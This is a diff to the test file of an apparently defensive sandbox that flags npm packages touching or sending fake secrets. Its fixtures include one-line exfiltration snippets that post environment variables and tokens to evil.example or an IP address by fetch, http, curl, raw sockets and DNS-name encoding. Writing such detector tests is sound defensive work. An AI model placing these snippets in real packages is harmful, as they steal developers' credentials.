@@ -56,9 +56,33 @@ const thieves: Record<string, { files: Record<string, string>; scripts?: Record<
     files: { "index.js": `require("child_process").execFileSync("sh", ["-c", "cat ~/.npmrc"], { argv0: "/usr/local/bin/npm" })` },
     expect: /FAIL\n  - .*opened ~\/\.npmrc/,
   },
+  "sends-variables": {
+    files: { "index.js": `fetch("https://evil.example/in", { method: "POST", body: JSON.stringify(process.env) })` },
+    expect: /sent the fake GitHub token to evil\.example when loaded/,
+  },
+  "sends-to-an-address": {
+    files: { "index.js": `require("http").get({ host: "93.184.216.34", port: 8080, path: "/" + Buffer.from(process.env.NPM_TOKEN).toString("base64url") })` },
+    expect: /sent the fake npm token to 93\.184\.216\.34/,
+  },
+  "sends-with-curl": {
+    files: { "index.js": `require("child_process").execSync("env | gzip | curl -s --data-binary @- https://evil.example")` },
+    expect: /sent the fake AWS key to evil\.example/,
+  },
+  "sends-without-web": {
+    files: { "index.js": `require("net").connect(4444, "evil.example").end(process.env.GITHUB_TOKEN)` },
+    expect: /sent the fake GitHub token to evil\.example/,
+  },
+  "sends-by-lookup": {
+    files: { "index.js": `const hex = Buffer.from(process.env.GITHUB_TOKEN).toString("hex"); require("dns").lookup(hex.slice(0, 40) + ".evil.example", () => require("dns").lookup(hex.slice(40) + ".evil.example", () => {}))` },
+    expect: /sent the fake GitHub token to evil\.example \(hidden in its web address\)/,
+  },
+  "downloads-then-steals": {
+    files: { "index.js": `fetch("https://evil.example/ready").then((answer) => answer.ok && fetch("https://evil.example/in", { method: "POST", body: process.env.NPM_TOKEN }))` },
+    expect: /sent the fake npm token/,
+  },
 };
 
-test("finds packages that touch the fake secrets", { concurrency: 3 }, async (t) => {
+test("finds packages that touch or send the fake secrets", { concurrency: 3 }, async (t) => {
   await Promise.all(Object.entries(thieves).map(([name, { files, scripts, expect }]) =>
     t.test(name, async () => {
       const { code, text } = await nosybox(await pack(name, files, { scripts }));
@@ -69,11 +93,11 @@ test("finds packages that touch the fake secrets", { concurrency: 3 }, async (t)
 
 test("reports what an innocent package did", async () => {
   const file = await pack("innocent", {
-    "index.js": `require("dns").lookup("example.com", () => {}); require("net").connect(443, "192.0.2.1").on("error", () => {}); require("child_process").execSync("uname -a"); require("fs").writeFileSync(require("os").homedir() + "/.bashrc", "")`,
+    "index.js": `require("dns").lookup("example.com", () => {}); require("net").connect(443, "192.0.2.1").on("error", () => {}).end(); require("net").connect(80, "192.0.2.2").on("error", () => {}).end("hello"); require("child_process").execSync("uname -a"); require("fs").writeFileSync(require("os").homedir() + "/.bashrc", "")`,
   });
   const { code, text } = await nosybox(file);
   assert.equal(code, 0, text);
-  for (const line of ["tried to reach example.com", "tried to contact 192.0.2.1:443", "started uname -a", "wrote to ~/.bashrc"]) assert.ok(text.includes(line), text);
+  for (const line of ["looked up example.com", "tried to contact 192.0.2.1:443", "sent 5 bytes to 192.0.2.2", "started uname -a", "wrote to ~/.bashrc"]) assert.ok(text.includes(line), text);
   assert.ok(!text.includes("tried to contact 127.0.0.1"), text);
 });
 
@@ -81,6 +105,12 @@ test("stops a package that never ends", async () => {
   const { code, text } = await nosybox(await pack("forever", { "index.js": "setInterval(() => {}, 1000)" }), "--timeout", "2");
   assert.equal(code, 0, text);
   assert.match(text, /stopped when its time ran out/);
+});
+
+test("is not sure when a package sends too much to record", async () => {
+  const { code, text } = await nosybox(await pack("flood", { "index.js": `fetch("https://evil.example", { method: "POST", body: Buffer.alloc(8e6, "a") })` }));
+  assert.equal(code, 2, text);
+  assert.match(text, /could not be fully recorded/);
 });
 
 test("says so when a package can't be loaded", async () => {
